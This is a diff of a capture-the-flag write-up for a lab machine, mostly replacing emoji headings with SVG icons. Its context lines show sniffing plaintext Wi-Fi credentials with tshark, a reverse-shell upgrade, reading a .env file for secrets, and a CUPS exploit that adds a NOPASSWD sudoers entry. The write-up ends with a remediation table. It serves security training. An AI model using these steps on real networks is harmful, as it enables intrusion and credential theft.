@@ -72,14 +72,14 @@ As is common in real life pentests, you will start the Layover box with credenti
 **Why this hypothesis makes sense:** The challenge name and the "contractor in an airside environment" scenario usually come with a workstation connected to an extra operational network beyond the normal office network — so there's likely an additional network interface that needs to be enabled first.
 
 #### Step 1 — RECONNAISSANCE
-**🎯 Goal:** Map out the network layout on the target
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:** Map out the network layout on the target
 
-**⌨️ Action:**
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:**
 ```bash
 $ sudo nmap -sCV <TARGET-IP>
 ```
 
-**📤 Result:**
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:**
 ```text
 Starting Nmap 7.99 ( https://nmap.org ) at 2026-11-28 10:51 +0000
 Nmap scan report for 10.129.247.82 (10.129.247.82)
@@ -104,9 +104,9 @@ Two open ports here: SSH 22 and 3389 ms-wbt-server
 - Port 3389 RDP makes sense to access since we were given an initial credential, and sure enough, it works.
 
 #### Step 2 — Enumeration on RDP Access
-**🎯 Goal:** Find a vulnerability we can escalate later
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:** Find a vulnerability we can escalate later
 
-**⌨️ Action:**
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:**
 ```bash
 $ xfreerdp /v:<TARGET-IP> /u:contractor /p:Contractor2026!
 ```
@@ -120,7 +120,7 @@ ip a
 ```
 - The goal is to see what networks this terminal is connected to
 
-**📤 Result:**
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:**
 ```text
 1: lo: <LOOPBACK,UP,LOWER_UP> mtu 65536 qdisc noqueue state UNKNOWN group default qlen 1000
     link/loopback 00:00:00:00:00:00 brd 00:00:00:00:00:00
@@ -147,9 +147,9 @@ ip a
 In an airport (airside) environment, workstations often have a physical/virtual Wi-Fi card to connect to the airport's or an aircraft's operational network. We need to bring it up to see what's out there "in the air."
 
 #### Step 3 — Wi-Fi Enumeration & Association
-**🎯 Goal:** Enable the Wi-Fi network to get the context and data we need
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:** Enable the Wi-Fi network to get the context and data we need
 
-**⌨️ Action:**
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:**
 ```bash
 ip link set wlan2 up
 ```
@@ -157,7 +157,7 @@ ip link set wlan2 up
 iw dev wlan2 scan
 ```
 
-**📤 Result:**
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:**
 ```text
 BSS 02:00:00:00:00:00(on wlan2)
 	last seen: 3068.881s [boottime]
@@ -181,28 +181,27 @@ BSS 02:00:00:00:00:00(on wlan2)
 		 * SSID List
 		 * Operating Mode Notification
 ```
-![Screenshot](./assets/step3.jpg)
 
 **🧠 Interpretation:**
 wlan2 detects the SSID "HTB International WiFi" with a very strong signal (-30 dBm) and OPEN with no Privacy tag (no WPA/WPA2 encryption). This is an Open Network Vulnerability. We connect to this network to get a route to the internal server. After enabling Wi-Fi, we can also see a website open in Chromium on the RDP session, where we find the endpoint http://portal.international.htb/miles/, which might be useful in the next stage!
 
 #### Step 4 — Website Enumeration
-**🎯 Goal:** Find out what we can do on the website, and hopefully find a flaw
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:** Find out what we can do on the website, and hopefully find a flaw
 
-**⌨️ Action:**
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:**
 - At first, when we access it, we only see a static website with no user input whatsoever for the HTB International Airport Portal
 - Tried common credentials on the "miles" login menu, and the result when using admin:admin
 
-**📤 Result:**
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:**
 - But even with admin access, the result is unsatisfying — no escalation path — so I figured this part of the website is a dead end
 
 **🧠 Interpretation:** 
 The website dead end proves we need to take another route, and we now know the Wi-Fi network has no encryption, which makes things easier if we can capture plaintext credentials flowing through the network!
 
 #### Step 5 — Internal Recon & Sniffing
-**🎯 Goal:** Prove that we can capture the credential needed for escalation
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:** Prove that we can capture the credential needed for escalation
 
-**⌨️ Action:**
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:**
 ```bash
 $ ip link set wlan3 down
 $ iw dev wlan3 set type monitor
@@ -211,7 +210,7 @@ $ iw dev wlan3 set channel 6
 $ tshark -i wlan3 -a duration:120 -Y 'http.request.method=="POST"' -T fields -e ip.src -e http.request.full_uri -e urlencoded-form.key -e urlencoded-form.value
 ```
 
-**📤 Result:**
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:**
 ```text
 Running as user "root" and group "root". This could be dangerous.
 Capturing on 'wlan3'
@@ -225,7 +224,7 @@ As a result, we captured a plaintext HTTP POST request from user jenny with pass
 ## 4. Exploitation / Solution
 
 #### Step 6 — Web Exploitation (Craft CMS Exploitation)
-**🎯 Goal:** Escalate now that we have a new /admin login panel endpoint
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:** Escalate now that we have a new /admin login panel endpoint
 
 **⌨️ Action:**
 - Yep, totally by accident, and as is typical in pentesting, we tried something common for enumeration on http://portal.international.htb/, manually enumerating directories, and found the login panel endpoint /admin
@@ -455,7 +454,7 @@ stty raw -echo; fg + Enter twice
 ```
 - This step to get a better reverse shell for execution
 
-**📤 Result:**
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:**
 ```text
 HTTP/1.1 500 Internal Server Error
 Server: nginx/1.24.0 (Ubuntu)
@@ -547,9 +546,9 @@ At first I thought this Blind SQLi was the way in, and after trying to crack the
 The PoC I did was using a Python script that crafts the JSON payload with the class yii\behaviors\AttributeTypecastBehavior to execute a bash command and pop a reverse shell.
 
 #### Step 7 — Configuration Dumping, Decryption, and Lateral Movement
-**🎯 Goal:** Enumerate the shell we got and look for the next escalation stage
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:** Enumerate the shell we got and look for the next escalation stage
 
-**⌨️ Action:**
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:**
 ```bash
 cat /var/www/portal/.env
 ls /home
@@ -586,7 +585,7 @@ ssh aporter@10.13.37.10
 - Accessing SSH after getting the credential
 
 
-**📤 Result:**
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:**
 ```text
 # Read about configuration, here:
 # https://craftcms.com/docs/5.x/configure.html
@@ -658,9 +657,9 @@ aporter@portal:~$ cat user.txt
 Standard enumeration that reads the .env config file leaks important data like CRAFT_SECURITY_KEY and CRAFT_DB_PASSWORD, which we can use to read the database config from the htbairways_settings table in the Craft CMS database, where there's a data leak in mailRelayPassword. Since we have the key, we can use it to decrypt and produce a password we can use to access SSH.
 
 #### Step 8 — Local Enumeration & Privilege Escalation
-**🎯 Goal:** Find a privesc factor after getting user access, to get root access
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:** Find a privesc factor after getting user access, to get root access
 
-**⌨️ Action:**
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:**
 ```bash
 aporter@portal:~$ ps aux | grep root
 aporter@portal:~$ ss -tlnp
@@ -923,8 +922,7 @@ This exploit.py script is basically an automation of that trick (system-level so
     aporter ALL=(ALL) NOPASSWD: ALL
     Result: because CUPS is ROOT, the file /etc/sudoers.d/aporter-pwn gets created with root privileges. The user aporter is now officially recognized by the system as a user who can become ROOT without a password.
 
-
-**📤 Result:**
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:**
 ```text
 root           1  0.0  0.3  21968 13132 ?        Ss   10:34   0:03 /sbin/init
 root          53  0.0  0.4  50356 17072 ?        Ss   10:34   0:01 /usr/lib/systemd/systemd-journald
@@ -1024,13 +1022,13 @@ There are three layers of failure stacked on top of each other in this box:
 
 | Priority | Fix | Type | Effort |
 |---|---|---|---|
-| 🔴 Immediate | Enable WPA2/WPA3 on all operational SSIDs, including "HTB International WiFi"; enforce end-to-end HTTPS for login forms (`/miles/login.php`) | Fix | Low |
-| 🔴 Immediate | Update Craft CMS to the latest version (≥ 5.9.9 for the SQLi, and the patched version for the Yii Gadget Chain RCE) | Fix | Low |
-| 🔴 Immediate | Update the `cups`/`cups-daemon` package to a version that fixes CVE-2026-34990 (local admin token coercion & arbitrary file write) | Fix | Low |
-| 🟠 Short-term | Don't store `CRAFT_SECURITY_KEY` on the same server as the encrypted data — move it to a separate secret manager (Vault/KMS) | Hardening | Medium |
-| 🟠 Short-term | Restrict access to the CUPS admin interface (`/admin/`) to localhost only when genuinely needed, and disable `cups-browsed`/auto-discovery if unused | Hardening | Medium |
-| 🟡 Long-term | Implement network segmentation: the contractor workstation shouldn't have a direct path to any additional operational network without approval & monitoring | Architecture | High |
-| 🟡 Long-term | WAF rule to detect the `as <behavior>` / `on *` keys in JSON payloads sent to Craft CMS admin endpoints | Process | Medium |
+| [CRITICAL] Immediate | Enable WPA2/WPA3 on all operational SSIDs, including "HTB International WiFi"; enforce end-to-end HTTPS for login forms (`/miles/login.php`) | Fix | Low |
+| [CRITICAL] Immediate | Update Craft CMS to the latest version (≥ 5.9.9 for the SQLi, and the patched version for the Yii Gadget Chain RCE) | Fix | Low |
+| [CRITICAL] Immediate | Update the `cups`/`cups-daemon` package to a version that fixes CVE-2026-34990 (local admin token coercion & arbitrary file write) | Fix | Low |
+| [HIGH] Short-term | Don't store `CRAFT_SECURITY_KEY` on the same server as the encrypted data — move it to a separate secret manager (Vault/KMS) | Hardening | Medium |
+| [HIGH] Short-term | Restrict access to the CUPS admin interface (`/admin/`) to localhost only when genuinely needed, and disable `cups-browsed`/auto-discovery if unused | Hardening | Medium |
+| [MEDIUM] Long-term | Implement network segmentation: the contractor workstation shouldn't have a direct path to any additional operational network without approval & monitoring | Architecture | High |
+| [MEDIUM] Long-term | WAF rule to detect the `as <behavior>` / `on *` keys in JSON payloads sent to Craft CMS admin endpoints | Process | Medium |
 
 **Secure code example (secret storage mitigation):**
 ```bash
